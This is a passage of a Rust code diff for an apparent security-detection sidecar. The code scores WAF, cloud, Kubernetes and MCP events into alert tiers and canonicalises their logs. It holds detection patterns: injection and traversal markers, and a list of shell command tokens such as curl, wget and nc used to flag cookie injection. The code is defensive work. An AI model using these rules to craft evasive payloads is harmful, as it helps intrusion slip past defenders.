+            let is_specific = p.target_id.starts_with("pod:")
+                || p.target_id.starts_with("host:")
+                || p.target_id.starts_with("res:");
+            if is_specific {
+                let tgt_key = (req.tenant_id.as_str(), p.target_id.as_str());
+                let tw = *target_wave_counts.get(&tgt_key).unwrap_or(&0);
+                w_idx = w_idx.max(tw);
+                target_wave_counts.insert(tgt_key, w_idx + 1);
+            }
+            entity_wave_counts.insert(ent_key, w_idx + 1);
+            if waves.len() <= w_idx {
+                waves.resize_with(w_idx + 1, Vec::new);
+            }
+            waves[w_idx].push(pi);
+        }
+
+        for wave in waves {
+            let step_t0 = Instant::now();
+            let w_len = wave.len();
+            let mut prepared: Vec<Option<PreparedContext>> = (0..w_len).map(|_| None).collect();
+            let mut fast_exit_info: Vec<Option<(bool, f32)>> = vec![None; w_len];
+
+            {
+                let mut reg = lock_unpoisoned(&self.tenants);
+                for (wi, &pi) in wave.iter().enumerate() {
+                    let p = &pending[pi];
+                    let req = &reqs[p.idx];
+                    let tenant = reg.get_or_create(&req.tenant_id);
+                    let is_al = tenant.allowlist_entities.contains(&req.entity_id);
+                    let thr_off = *tenant.threshold_offsets.get(&p.surface).unwrap_or(&0.0);
+                    let is_denied = self.detectors.denied_re.is_match(&p.canon)
+                        || matches!(req.http_status, Some(401) | Some(403));
+                    let is_specific = p.target_id.starts_with("pod:")
+                        || p.target_id.starts_with("host:")
+                        || p.target_id.starts_with("res:");
+                    let prior_clean = tenant
+                        .actors
+                        .get(&req.entity_id)
+                        .map(|s| s.high_hits == 0 && s.last_ent_score < -1.5)
+                        .unwrap_or(true);
+                    let is_neural_blk = self.should_neural_auto_block(
+                        &p.surface,
+                        p.sql_in_prose,
+                        p.base_score,
+                        p.pf_score,
+                        thr_off,
+                    );
+                    if p.surface == "http_waf"
+                        && !is_denied
+                        && !is_specific
+                        && ((prior_clean && p.base_score <= -2.2) || is_neural_blk)
+                    {
+                        fast_exit_info[wi] = Some((is_al, thr_off));
+                        continue;
+                    }
+                    let ctx = self.prepare_context_in_tenant(
+                        tenant,
+                        req,
+                        &p.canon,
+                        &p.surface,
+                        &p.target_id,
+                        &p.syntax_flags,
+                        p.sql_in_prose,
+                        p.now_ts,
+                    );
+                    prepared[wi] = Some(ctx);
+                }
+            }
+
+            // Batch state_step.onnx across all active actors + specific-asset targets in this wave
+            let mut step_u: Vec<f32> = Vec::new();
+            let mut step_f: Vec<f32> = Vec::new();
+            let mut step_dt: Vec<f32> = Vec::new();
+            let mut step_st: Vec<f32> = Vec::new();
+            let mut step_zb: Vec<f32> = Vec::new();
+            let mut actor_slot_idx: Vec<Option<usize>> = vec![None; w_len];
+            let mut target_slot_idx: Vec<Option<usize>> = vec![None; w_len];
+
+            for (wi, &pi) in wave.iter().enumerate() {
+                if let Some(ref ctx) = prepared[wi] {
+                    let p = &pending[pi];
+                    let a_row = step_dt.len();
+                    actor_slot_idx[wi] = Some(a_row);
+                    step_u.extend_from_slice(&p.u_emb);
+                    step_f.extend_from_slice(&ctx.f_vec);
+                    step_dt.push(ctx.dt_sec);
+                    step_st.extend_from_slice(&ctx.actor_state_prev);
+                    step_zb.push(p.base_score);
+
+                    let is_specific = p.target_id.starts_with("pod:")
+                        || p.target_id.starts_with("host:")
+                        || p.target_id.starts_with("res:");
+                    if is_specific {
+                        let t_row = step_dt.len();
+                        target_slot_idx[wi] = Some(t_row);
+                        step_u.extend_from_slice(&p.u_emb);
+                        step_f.extend_from_slice(&ctx.f_vec);
+                        step_dt.push(ctx.target_dt);
+                        step_st.extend_from_slice(&ctx.target_state_prev);
+                        step_zb.push(p.base_score);
+                    }
+                }
+            }
+
+            let step_out = if !step_dt.is_empty() {
+                Some(self.step_state_raw(
+                    step_dt.len(),
+                    step_u,
+                    step_f,
+                    step_dt,
+                    step_st,
+                    step_zb,
+                )?)
+            } else {
+                None
+            };
+            let per_item_step_ms = step_t0.elapsed().as_secs_f64() * 1000.0 / (w_len.max(1) as f64);
+
+            let mut wave_decisions: Vec<(usize, ScoreDecision)> = Vec::with_capacity(w_len);
+            {
+                let mut reg = lock_unpoisoned(&self.tenants);
+                for (wi, &pi) in wave.iter().enumerate() {
+                    let p = &pending[pi];
+                    let req = &reqs[p.idx];
+                    let base_score = p.base_score;
+                    let is_benign_sql_prose = p.sql_in_prose;
+                    let is_specific = p.target_id.starts_with("pod:")
+                        || p.target_id.starts_with("host:")
+                        || p.target_id.starts_with("res:");
+
+                    let (
+                        raw_ev_sc,
+                        actor_ent_score,
+                        target_ent_score,
+                        active_stages,
+                        dt_sec,
+                        is_al,
+                        thr_off,
+                        prior_hi,
+                        prev_ent_s,
+                        prev_esc,
+                        err_1m,
+                        is_clean_auto,
+                        is_readonly_auto,
+                        chain_boost,
+                        pin_pre,
+                        actor_next_st,
+                        target_next_st,
+                    ) = if let Some(ref ctx) = prepared[wi] {
+                        let (ref ev_o, ref ent_o, ref stg_o, ref st_o) =
+                            step_out.as_ref().expect("step_out present");
+                        let a_row = actor_slot_idx[wi].expect("actor row");
+                        let ev_sc = ev_o[a_row];
+                        let a_ent = ent_o[a_row];
+                        let (t_ent, t_next) = if let Some(t_row) = target_slot_idx[wi] {
+                            (
+                                ent_o[t_row],
+                                Some(&st_o[t_row * state_elems..(t_row + 1) * state_elems]),
+                            )
+                        } else {
+                            (-4.0, None)
+                        };
+                        let mut stgs: Vec<(String, f32)> = (0..NUM_STAGES)
+                            .filter_map(|si| {
+                                let lv = stg_o[a_row * NUM_STAGES + si];
+                                let pr = 1.0 / (1.0 + (-lv.clamp(-20.0, 20.0)).exp());
+                                if pr >= 0.45 {
+                                    Some((STAGE_NAMES[si].to_string(), (pr * 1000.0).round() / 1000.0))
+                                } else {
+                                    None
+                                }
+                            })
+                            .collect();
+                        stgs.sort_by(|a, b| {
+                            b.1.partial_cmp(&a.1).unwrap_or(std::cmp::Ordering::Equal)
+                        });
+                        stgs.truncate(4);
+                        (
+                            ev_sc,
+                            a_ent,
+                            t_ent,
+                            stgs,
+                            ctx.dt_sec,
+                            ctx.is_al,
+                            ctx.thr_off,
+                            ctx.prior_hi,
+                            ctx.prev_ent_s,
+                            ctx.prev_esc,
+                            ctx.err_1m,
+                            ctx.is_clean_auto,
+                            ctx.is_readonly_auto,
+                            ctx.chain_boost,
+                            ctx.pin_pre,
+                            Some(&st_o[a_row * state_elems..(a_row + 1) * state_elems]),
+                            t_next,
+                        )
+                    } else {
+                        let (al, off) = fast_exit_info[wi].unwrap_or((false, 0.0));
+                        (
+                            base_score,
+                            base_score,
+                            -4.0,
+                            Vec::new(),
+                            0.0,
+                            al,
+                            off,
+                            0,
+                            -3.0,
+                            0.0,
+                            0,
+                            false,
+                            false,
+                            0.0,
+                            false,
+                            None,
+                            None,
+                        )
+                    };
+
+                    let raw_eff_ent = if is_specific && raw_ev_sc >= 0.0 {
+                        actor_ent_score.max(target_ent_score)
+                    } else {
+                        actor_ent_score
+                    };
+                    let esc_t = (raw_eff_ent - raw_ev_sc).max(0.0);
+                    let dec_esc = if dt_sec > 0.0 {
+                        prev_esc * (-(std::f32::consts::LN_2 / 10.0) * dt_sec.min(600.0)).exp()
+                    } else {
+                        0.0
+                    };
+                    let delta_esc = (esc_t - dec_esc).max(0.0);
+                    let event_score = if is_readonly_auto {
+                        raw_ev_sc.min(-2.5)
+                    } else if is_clean_auto {
+                        raw_ev_sc.min(raw_eff_ent)
+                    } else {
+                        raw_ev_sc + 0.5 * chain_boost
+                    };
+                    let eff_ent_score = if is_readonly_auto {
+                        raw_eff_ent.min(-2.5)
+                    } else if is_clean_auto {
+                        (raw_ev_sc + delta_esc).min(raw_eff_ent)
+                    } else {
+                        raw_eff_ent + chain_boost
+                    };
+                    let is_cloud_audit_tamper = p.surface == "cloud_iam"
+                        && !p.canon.contains("status=Failure")
+                        && self.detectors.cloud_tamper_re.is_match(&p.canon);
+                    let is_http_auth_bruteforce = p.surface == "http_waf"
+                        && matches!(req.http_status, Some(401) | Some(403))
+                        && err_1m >= 10;
+                    let ent_thr = self.manifest.default_threshold.max(0.0) + thr_off;
+                    let is_borderline = eff_ent_score >= ent_thr && !is_benign_sql_prose;
+                    let neural_auto_block = self.should_neural_auto_block(
+                        &p.surface,
+                        is_benign_sql_prose,
+                        base_score,
+                        p.pf_score,
+                        thr_off,
+                    );
+                    let syntax_evidence = if neural_auto_block {
+                        format!("neural:high_conf(z={:.2})", base_score)
+                    } else {
+                        String::new()
+                    };
+                    let tier = if is_al {
+                        "allowlisted"
+                    } else if is_benign_sql_prose || is_readonly_auto {
+                        "allow"
+                    } else if neural_auto_block {
+                        "auto_block"
+                    } else if is_cloud_audit_tamper
+                        || is_http_auth_bruteforce
+                        || eff_ent_score >= ent_thr + 0.85
+                        || (is_borderline && prior_hi >= 1)
+                    {
+                        "incident_page"
+                    } else if is_borderline || event_score >= ent_thr - 1.0 {
+                        "verify"
+                    } else if event_score >= ent_thr - 2.0 {
+                        "watch"
+                    } else {
+                        "allow"
+                    }
+                    .to_string();
+
+                    let delta_s = eff_ent_score - prev_ent_s;
+                    let top_stage = active_stages
+                        .first()
+                        .map(|x| x.0.clone())
+                        .unwrap_or_else(|| "none".to_string());
+
+                    let top_evidence = if !is_benign_sql_prose && (actor_next_st.is_some() || neural_auto_block) {
+                        let tenant = reg.get_or_create(&req.tenant_id);
+                        let out_ev = if let Some(slot) = tenant.actors.get_mut(&req.entity_id) {
+                            if let Some(st_vec) = actor_next_st {
+                                slot.set_state_f32(&req.entity_id, st_vec);
+                            }
+                            slot.last_ent_score = eff_ent_score;
+                            slot.last_esc = esc_t;
+                            if is_borderline || neural_auto_block {
+                                slot.high_hits = slot.high_hits.saturating_add(1);
+                            }
+                            if neural_auto_block || is_borderline || delta_s >= 0.5 {
+                                slot.evidence.push(EvidenceItem {
+                                    ts: p.now_ts,
+                                    surface: p.surface.clone(),
+                                    event_score,
+                                    entity_score: eff_ent_score,
+                                    delta_score: delta_s,
+                                    top_stage,
+                                    syntax_evidence: syntax_evidence.clone(),
+                                });
+                                slot.evidence.sort_by(|a, b| {
+                                    b.delta_score
+                                        .partial_cmp(&a.delta_score)
+                                        .unwrap_or(std::cmp::Ordering::Equal)
+                                });
+                                slot.evidence.truncate(5);
+                            }
+                            if matches!(tier.as_str(), "auto_block" | "incident_page" | "verify") {
+                                slot.evidence.iter().take(3).cloned().collect()
+                            } else {
+                                Vec::new()
+                            }
+                        } else if neural_auto_block {
+                            vec![EvidenceItem {
+                                ts: p.now_ts,
+                                surface: p.surface.clone(),
+                                event_score,
+                                entity_score: eff_ent_score,
+                                delta_score: delta_s,
+                                top_stage,
+                                syntax_evidence: syntax_evidence.clone(),
+                            }]
+                        } else {
+                            Vec::new()
+                        };
+                        tenant
+                            .actors
+                            .set_pinned(&req.entity_id, pin_pre || is_borderline || neural_auto_block);
+                        if let Some(t_vec) = target_next_st {
+                            let t_fp16: Vec<f16> = t_vec.iter().map(|&v| f16::from_f32(v)).collect();
+                            tenant.set_target_state(&p.target_id, p.now_ts, t_fp16);
+                            tenant
+                                .targets
+                                .set_pinned(&p.target_id, pin_pre || is_borderline || neural_auto_block);
+                        }
+                        out_ev
+                    } else {
+                        Vec::new()
+                    };
+
+                    let latency_ms = p.enc_latency_ms + per_item_step_ms;
+                    self.total_events.fetch_add(1, std::sync::atomic::Ordering::Relaxed);
+                    if tier == "auto_block" {
+                        self.auto_blocks.fetch_add(1, std::sync::atomic::Ordering::Relaxed);
+                    } else if tier == "incident_page" {
+                        self.incident_pages.fetch_add(1, std::sync::atomic::Ordering::Relaxed);
+                    }
+                    self.record_latency(latency_ms);
+
+                    wave_decisions.push((
+                        p.idx,
+                        ScoreDecision {
+                            tenant_id: req.tenant_id.clone(),
+                            entity_id: req.entity_id.clone(),
+                            target_id: p.target_id.clone(),
+                            ts: p.now_ts,
+                            dt_sec,
+                            surface: p.surface.clone(),
+                            tier,
+                            event_score,
+                            entity_score: eff_ent_score,
+                            target_entity_score: target_ent_score,
+                            base_score,
+                            syntax_hit: false,
+                            syntax_evidence,
+                            active_stages,
+                            latency_ms,
+                            top_evidence,
+                        },
+                    ));
+                }
+            }
+            for (orig_idx, dec) in wave_decisions {
+                self.emit_decision_hook(&dec);
+                out[orig_idx] = Some(dec);
+            }
+        }
+        let _ = ctx_dim;
+        Ok(out.into_iter().map(|x| x.expect("decision filled")).collect())
     }
 
     pub fn record_feedback(
@@ -1500,29 +2885,25 @@ impl AldersonSidecar {
         is_false_positive: bool,
         entity_id: Option<&str>,
     ) -> serde_json::Value {
-        let tenant_arc = self.get_or_create_tenant(tenant_id);
-        let mut tenant = tenant_arc.lock().unwrap();
-        let new_offset = if is_false_positive {
+        let mut reg = lock_unpoisoned(&self.tenants);
+        let tenant = reg.get_or_create(tenant_id);
+        let cur = tenant.threshold_offsets.entry(surface.to_string()).or_insert(0.0);
+        if is_false_positive {
             self.feedback_fp.fetch_add(1, std::sync::atomic::Ordering::Relaxed);
-            let cur = tenant.threshold_offsets.entry(surface.to_string()).or_insert(0.0);
             *cur = (*cur + 0.15).min(0.75);
-            let v = *cur;
             if let Some(eid) = entity_id {
                 tenant.allowlist_entities.insert(eid.to_string());
             }
-            v
         } else {
             self.feedback_tp.fetch_add(1, std::sync::atomic::Ordering::Relaxed);
-            let cur = tenant.threshold_offsets.entry(surface.to_string()).or_insert(0.0);
             *cur = (*cur - 0.05).max(0.0);
-            *cur
-        };
+        }
         serde_json::json!({
             "status": "recorded",
             "tenant_id": tenant_id,
             "surface": surface,
             "is_false_positive": is_false_positive,
-            "threshold_offset": new_offset,
+            "threshold_offset": *cur,
         })
     }
 
@@ -1536,16 +2917,14 @@ impl AldersonSidecar {
             sketch_bytes,
             last_seal_hex,
         ) = {
-            let handles: Vec<Arc<Mutex<TenantStore>>> =
-                self.tenants.read().unwrap().values().cloned().collect();
+            let mut reg = lock_unpoisoned(&self.tenants);
             let mut active_entities = 0usize;
             let mut active_targets = 0usize;
             let mut stale_entities = 0usize;
             let mut z_recoveries = 0u64;
             let mut sketch_bytes = 0usize;
             let mut last_seal = [0u8; 32];
-            for h in &handles {
-                let mut t = h.lock().unwrap();
+            for t in reg.map.values_mut() {
                 active_entities += t.actors.len();
                 active_targets += t.targets.len();
                 stale_entities += t.actors.stale_len() + t.targets.stale_len();
@@ -1554,7 +2933,7 @@ impl AldersonSidecar {
                 last_seal = t.seal_epoch();
             }
             (
-                handles.len(),
+                reg.map.len(),
                 active_entities,
                 active_targets,
                 stale_entities,
@@ -1566,9 +2945,9 @@ impl AldersonSidecar {
         let ram_kb = ((active_entities + active_targets + stale_entities) * self.manifest.state_bytes_fp16
             + sketch_bytes) as f64
             / 1024.0;
-        let lats: Vec<f64> = self.latencies_ms.lock().unwrap().iter().copied().collect();
+        let lats: Vec<f64> = lock_unpoisoned(&self.latencies_ms).iter().copied().collect();
         let (p50, p99) = percentiles(&lats);
-        let dispatcher = self.hooks.lock().unwrap().clone();
+        let dispatcher = lock_unpoisoned(&self.hooks).clone();
         let (hooks_cfg, hooks_del, hooks_fail, hooks_drop, hooks_dedup) = dispatcher
             .map(|d| d.summary_counts())
             .unwrap_or((0, 0, 0, 0, 0));
@@ -1630,7 +3009,7 @@ impl AldersonSidecar {
             self.feedback_fp.load(std::sync::atomic::Ordering::Relaxed),
             self.feedback_tp.load(std::sync::atomic::Ordering::Relaxed),
         );
-        let dispatcher = self.hooks.lock().unwrap().clone();
+        let dispatcher = lock_unpoisoned(&self.hooks).clone();
         if let Some(d) = dispatcher {
             out.push_str(&d.prometheus_lines());
         }
@@ -1779,95 +3158,849 @@ pub fn resolve_default_ort_dylib() -> Option<PathBuf> {
     None
 }
 
+const HTTP_BOILERPLATE_HEADERS: &[&str] = &[
+    "accept",
+    "accept-language",
+    "accept-encoding",
+    "accept-charset",
+    "connection",
+    "keep-alive",
+    "pragma",
+    "cache-control",
+    "upgrade-insecure-requests",
+    "dnt",
+    "content-length",
+    "sec-fetch-dest",
+    "sec-fetch-mode",
+    "sec-fetch-site",
+    "sec-fetch-user",
+    "sec-ch-ua",
+    "sec-ch-ua-mobile",
+    "sec-ch-ua-platform",
+    "sec-ch-ua-arch",
+    "sec-ch-ua-bitness",
+    "sec-ch-ua-model",
+    "sec-ch-ua-full-version",
+    "sec-ch-ua-full-version-list",
+    "sec-ch-ua-platform-version",
+    "sec-gpc",
+    "priority",
+    "purpose",
+    "te",
+];
+
+fn is_stage15_exempt(raw: &str, canon: &str, pf_score: f32) -> bool {
+    // 1. Escalate structured envelopes (`Content-Type: xml/soap/graphql`, and `multipart/form-data`
+    //    unless strongly benign `pf_score < -4.5`) — NEVER match `Accept: application/xhtml+xml`!
+    let head = truncate_utf8(raw, 1024);
+    for ln in head.lines().skip(1) {
+        let ls = ln.trim();
+        if ls.is_empty() {
+            break;
+        }
+        if let Some((k, v)) = ls.split_once(':') {
+            if k.trim().eq_ignore_ascii_case("content-type") {
+                let vl = v.to_ascii_lowercase();
+                if vl.contains("/xml")
+                    || vl.contains("+xml")
+                    || vl.contains("soap")
+                    || vl.contains("graphql")
+                {
+                    return true;
+                }
+                if vl.contains("multipart/form-data") && pf_score >= -4.5 {
+                    return true;
+                }
+            }
+        }
+    }
+    // 2. Always escalate URL path/query containing high-risk injection metacharacters or dotfiles
+    //    NOTE: NEVER match `" ... "` truncation ellipses — check explicit `../`, `..\`, `..;`!
+    let url_zone = canon
+        .split(" body=")
+        .next()
+        .unwrap_or(canon)
+        .split(" hdr=")
+        .next()
+        .unwrap_or(canon);
+    if url_zone.bytes().any(|b| matches!(b, b'\'' | b'<' | b'>' | b'`' | b'\\'))
+        || url_zone.contains("--")
+        || url_zone.contains("${")
+        || url_zone.contains("{{")
+        || url_zone.contains("%{")
+        || url_zone.contains("$(")
+        || url_zone.contains("../")
+        || url_zone.contains("..\\")
+        || url_zone.contains("..;")
+        || (url_zone.contains("/.") && !url_zone.contains("/.well-known/"))
+        || url_zone.contains("\";")
+        || url_zone.contains("/*")
+        || url_zone.contains("<!")
+        || url_zone.contains("<nul>")
+        || url_zone.contains("<crlf>")
+    {
+        return true;
+    }
+    // 3. Escalate explicit XML/DTD/template/SQL-hint-comment markers in body
+    let c_low = canon.to_ascii_lowercase();
+    c_low.contains("<?xml")
+        || c_low.contains("<!doctype")
+        || c_low.contains("<!entity")
+        || c_low.contains("/*!")
+        || c_low.contains("${")
+        || c_low.contains("{{")
+        || c_low.contains("%{")
+        || c_low.contains("<script")
+        || c_low.contains("';")
+        || c_low.contains("\";")
+        || c_low.contains("') ")
+        || c_low.contains("\") ")
+        || c_low.contains(" union ")
+}
+
+fn is_standard_browser_ua(val: &str) -> bool {
+    val.starts_with("Mozilla/5.0 (")
+        && val.len() <= 240
+        && !has_scanner_ua_token(val)
+        && !val.contains("..")
+        && !val
+            .bytes()
+            .any(|b| matches!(b, b'<' | b'>' | b'{' | b'}' | b'$' | b'\'' | b'"' | b'`' | b'|' | b'\\' | b'%' | b'&'))
+}
+
+fn filter_http_header(name: &str, val: &str) -> Option<String> {
+    let low = name.to_ascii_lowercase();
+    if val.is_empty() || HTTP_BOILERPLATE_HEADERS.contains(&low.as_str()) {
+        return None;
+    }
+    if low == "user-agent" && is_standard_browser_ua(val) {
+        return None;
+    }
+    if low == "host"
+        && val
+            .bytes()
+            .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'.' | b'-' | b':'))
+    {
+        return None;
+    }
+    if low == "cookie" {
+        let mut susp: Vec<String> = Vec::new();
+        let mut preserve_semi_raw = false;
+        for pair in val.split(';') {
+            let ps = pair.trim();
+            if ps.is_empty() {
+                continue;
+            }
+            let benign = if let Some((ck, cv)) = ps.split_once('=') {
+                let ck_s = ck.trim();
+                let cv_s = cv.trim();
+                !ck_s.is_empty()
+                    && ck_s.len() <= 64
+                    && cv_s.len() <= 128
+                    && !ck_s.contains("..")
+                    && !cv_s.contains("..")
+                    && ck_s
+                        .bytes()
+                        .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'_' | b'.' | b'-'))
+                    && cv_s
+                        .bytes()
+                        .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'_' | b'.' | b':' | b'-'))
+            } else {
+                // Bare `;`-separated command/injection segments (e.g. `session=x;id`, `;whoami`) are NOT valid RFC-6265 cookies!
+                let psl = ps.to_ascii_lowercase();
+                let looks_cmd_tok = matches!(
+                    psl.as_str(),
+                    "id" | "whoami" | "uname" | "pwd" | "ls" | "cat" | "sh" | "bash" | "env"
+                        | "printenv" | "ping" | "curl" | "wget" | "nc" | "sleep" | "echo" | "dir"
+                        | "ifconfig" | "ipconfig" | "netstat" | "ps" | "hostname"
+                );
+                if looks_cmd_tok {
+                    preserve_semi_raw = true;
+                    false
+                } else {
+                    ps.len() <= 64
+                        && ps
+                            .bytes()
+                            .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'_' | b'.' | b'-'))
+                }
+            };
+            if !benign {
+                if !ps.contains('=') {
+                    preserve_semi_raw = true;
+                }
+                susp.push(normalize_header_val(ps));
+            }
+        }
+        if susp.is_empty() {
+            return None;
+        }
+        let joined = if preserve_semi_raw {
+            format!(";{}", susp.join("; "))
+        } else {
+            susp.join("; ")
+        };
+        return Some(format!("{}:{}", name, truncate_utf8(&joined, 200)));
+    }
+    if low == "referer" || low == "origin" {
+        let vlow = val.to_ascii_lowercase();
+        if vlow.starts_with("http://") || vlow.starts_with("https://") {
+            if let Some((_, after)) = val.split_once("://") {
+                let path = match after.split_once('/') {
+                    Some((_, rest)) if !rest.is_empty() => format!("/{}", rest),
+                    _ => return None,
+                };
+                let dec = normalize_header_val(&path);
+                return Some(format!("{}:{}", name, truncate_utf8(&dec, 140)));
+            }
+        }
+    }
+    let dec = normalize_header_val(val);
+    Some(format!("{}:{}", name, truncate_utf8(&dec, 140)))
+}
+
+fn clean_json_str(v: Option<&serde_json::Value>, max_bytes: usize) -> String {
+    let raw = match v {
+        Some(serde_json::Value::String(s)) => s.clone(),
+        Some(serde_json::Value::Number(n)) => n.to_string(),
+        Some(serde_json::Value::Bool(b)) => b.to_string(),
+        _ => return String::new(),
+    };
+    let s = raw.split_whitespace().collect::<Vec<_>>().join(" ");
+    if s.is_empty() || matches!(s.as_str(), "-" | "null" | "None" | "{}" | "[]") {
+        return String::new();
+    }
+    if s.len() > max_bytes {
+        format!("{}...", truncate_utf8(&s, max_bytes))
+    } else {
+        s
+    }
+}
+
+fn short_aws_service(s: &str) -> &str {
+    s.strip_suffix(".amazonaws.com").unwrap_or(s)
+}
+
+fn flatten_json_kv(v: &serde_json::Value, prefix: &str, out: &mut Vec<String>, max_items: usize) {
+    if out.len() >= max_items {
+        return;
+    }
+    match v {
+        serde_json::Value::Object(map) => {
+            for (k, val) in map {
+                if out.len() >= max_items {
+                    break;
+                }
+                let key = if prefix.is_empty() {
+                    k.clone()
+                } else {
+                    format!("{}.{}", prefix, k)
+                };
+                if val.is_object() || val.is_array() {
+                    flatten_json_kv(val, &key, out, max_items);
+                } else {
+                    let cs = clean_json_str(Some(val), 120);
+                    if !cs.is_empty() {
+                        out.push(format!("{}={}", key, cs));
+                    }
+                }
+            }
+        }
+        serde_json::Value::Array(arr) => {
+            for item in arr.iter().take(3) {
+                if out.len() >= max_items {
+                    break;
+                }
+                flatten_json_kv(item, prefix, out, max_items);
+            }
+        }
+        _ => {
+            let cs = clean_json_str(Some(v), 120);
+            if !cs.is_empty() {
+                if prefix.is_empty() {
+                    out.push(cs);
+                } else {
+                    out.push(format!("{}={}", prefix, cs));
+                }
+            }
+        }
+    }
+}
+
+fn canonicalize_json_value(root: &serde_json::Value) -> Option<String> {
+    let mut obj = root.as_object()?;
+    if let Some(serde_json::Value::Object(inner)) = obj.get("result") {
+        if obj.len() <= 4 {
+            obj = inner;
+        }
+    }
+    if let Some(serde_json::Value::Array(recs)) = obj.get("Records") {
+        let mut lines = Vec::new();
+        for r in recs.iter().take(20) {
+            if let Some(c) = canonicalize_json_value(r) {
+                lines.push(c);
+            }
+        }
+        if !lines.is_empty() {
+            return Some(lines.join("\n"));
+        }
+    }
+
+    // 1. MCP tool-call telemetry
+    let is_mcp_rpc = obj.get("jsonrpc").and_then(|v| v.as_str()) == Some("2.0")
+        && obj
+            .get("method")
+            .and_then(|v| v.as_str())
+            .map(|m| m.starts_with("tools/") || m.starts_with("resources/") || m.starts_with("prompts/"))
+            .unwrap_or(false);
+    if is_mcp_rpc || obj.contains_key("mcp_server") || (obj.contains_key("tool_name") && (obj.contains_key("agent_id") || obj.contains_key("arguments"))) {
+        let params = obj.get("params").and_then(|v| v.as_object());
+        let server = clean_json_str(obj.get("mcp_server").or_else(|| obj.get("server")).or_else(|| params.and_then(|p| p.get("server"))), 48);
+        let tool = clean_json_str(obj.get("tool_name").or_else(|| obj.get("tool")).or_else(|| params.and_then(|p| p.get("name"))).or_else(|| obj.get("method")), 64);
+        let actor = clean_json_str(obj.get("agent_id").or_else(|| obj.get("actor")), 64);
+        let mut args_out = Vec::new();
+        if let Some(a) = obj.get("arguments").or_else(|| params.and_then(|p| p.get("arguments"))) {
+            flatten_json_kv(a, "", &mut args_out, 8);
+        }
+        let mut parts = vec![format!(
+            "op=mcp:{}:{}",
+            if server.is_empty() { "mcp" } else { &server },
+            if tool.is_empty() { "call" } else { &tool }
+        )];
+        if !actor.is_empty() {
+            parts.push(format!("actor=Agent/{}", actor));
+        }
+        if !args_out.is_empty() {
+            parts.push(format!("args={}", args_out.join(" ")));
+        }
+        let res_txt = clean_json_str(
+            params
+                .and_then(|p| p.get("result").or_else(|| p.get("output")))
+                .or_else(|| obj.get("output"))
+                .or_else(|| match obj.get("result") {
+                    Some(v @ serde_json::Value::String(_)) => Some(v),
+                    _ => None,
+                }),
+            420,
+        );
+        if !res_txt.is_empty() {
+            parts.push(format!("result={}", res_txt));
+        }
+        return Some(parts.join(" "));
+    }
+
+    // 2. AWS CloudTrail
+    if obj.contains_key("eventSource") && obj.contains_key("eventName") {
+        let svc_raw = clean_json_str(obj.get("eventSource"), 80);
+        let svc = short_aws_service(&svc_raw);
+        let op = clean_json_str(obj.get("eventName"), 80);
+        let full_op = if !svc.is_empty() && !op.is_empty() {
+            format!("{}:{}", svc, op)
+        } else if !op.is_empty() {
+            op
+        } else {
+            "cloud_api".to_string()
+        };
+        let err = clean_json_str(obj.get("errorCode"), 64);
+        let msg = clean_json_str(obj.get("errorMessage"), 180);
+        let status = if err.is_empty() { "Success" } else { "Failure" };
+        let uid = obj.get("userIdentity").and_then(|v| v.as_object());
+        let utype = clean_json_str(uid.and_then(|u| u.get("type")), 32);
+        let mut uname = clean_json_str(
+            uid.and_then(|u| u.get("userName").or_else(|| u.get("arn")).or_else(|| u.get("principalId"))),
+            96,
+        );
+        if uname.contains("arn:aws:") {
+            if let Some(last) = uname.rsplit(':').next() {
+                uname = last.to_string();
+            }
+        }
+        let actor = match (utype.is_empty(), uname.is_empty()) {
+            (false, false) => format!("{}/{}", utype, uname),
+            (false, true) => utype,
+            (true, false) => uname,
+            (true, true) => String::new(),
+        };
+        let mfa = uid
+            .and_then(|u| u.get("sessionContext"))
+            .and_then(|s| s.get("attributes"))
+            .and_then(|a| a.get("mfaAuthenticated"))
+            .and_then(|v| v.as_str())
+            .map(|s| if s.eq_ignore_ascii_case("true") { "1" } else { "0" })
+            .unwrap_or("0");
+        let ip = clean_json_str(obj.get("sourceIPAddress"), 48);
+        let ua = clean_json_str(obj.get("userAgent"), 100);
+        let mut req_kv = Vec::new();
+        if let Some(rp) = obj.get("requestParameters") {
+            flatten_json_kv(rp, "", &mut req_kv, 8);
+        }
+        let mut parts = vec![format!("op={}", full_op), format!("status={}", status)];
+        if !err.is_empty() {
+            parts.push(format!("err={}", err));
+        }
+        if !actor.is_empty() {
+            parts.push(format!("actor={}", actor));
+        }
+        parts.push(format!("mfa={}", mfa));
+        if !ip.is_empty() {
+            parts.push(format!("ip={}", ip));
+        }
+        if !ua.is_empty() {
+            parts.push(format!("ua={}", ua));
+        }
+        if !req_kv.is_empty() {
+            parts.push(format!("req={}", req_kv.join(" ")));
+        }
+        if !msg.is_empty() {
+            parts.push(format!("msg={}", msg));
+        }
+        return Some(parts.join(" "));
+    }
+
+    // 3. Kubernetes Audit
+    if obj.contains_key("verb") && (obj.contains_key("objectRef") || obj.contains_key("requestURI")) {
+        let verb = clean_json_str(obj.get("verb"), 32);
+        let oref = obj.get("objectRef").and_then(|v| v.as_object());
+        let res = clean_json_str(oref.and_then(|r| r.get("resource")), 48);
+        let sub = clean_json_str(oref.and_then(|r| r.get("subresource")), 32);
+        let res_full = if !sub.is_empty() {
+            format!("{}/{}", res, sub)
+        } else {
+            res
+        };
+        let ns = clean_json_str(oref.and_then(|r| r.get("namespace")), 48);
+        let name = clean_json_str(oref.and_then(|r| r.get("name")), 64);
+        let actor = clean_json_str(obj.get("user").and_then(|u| u.get("username")), 80);
+        let code = clean_json_str(obj.get("responseStatus").and_then(|r| r.get("code")), 16);
+        let mut parts = vec![format!("op=k8s:{}:{}", verb, res_full)];
+        if !ns.is_empty() {
+            parts.push(format!("ns={}", ns));
+        }
+        if !name.is_empty() {
+            parts.push(format!("target={}", name));
+        }
+        if !code.is_empty() {
+            parts.push(format!("status={}", code));
+        }
+        if !actor.is_empty() {
+            parts.push(format!("actor={}", actor));
+        }
+        return Some(parts.join(" "));
+    }
+
+    // 4. Tetragon eBPF
+    for key in ["process_exec", "process_kprobe", "process_exit", "process_connect"] {
+        if let Some(payload) = obj.get(key).and_then(|v| v.as_object()) {
+            let proc = payload.get("process").and_then(|v| v.as_object());
+            let bin = clean_json_str(proc.and_then(|p| p.get("binary")), 120);
+            let cmd = clean_json_str(proc.and_then(|p| p.get("arguments")), 280);
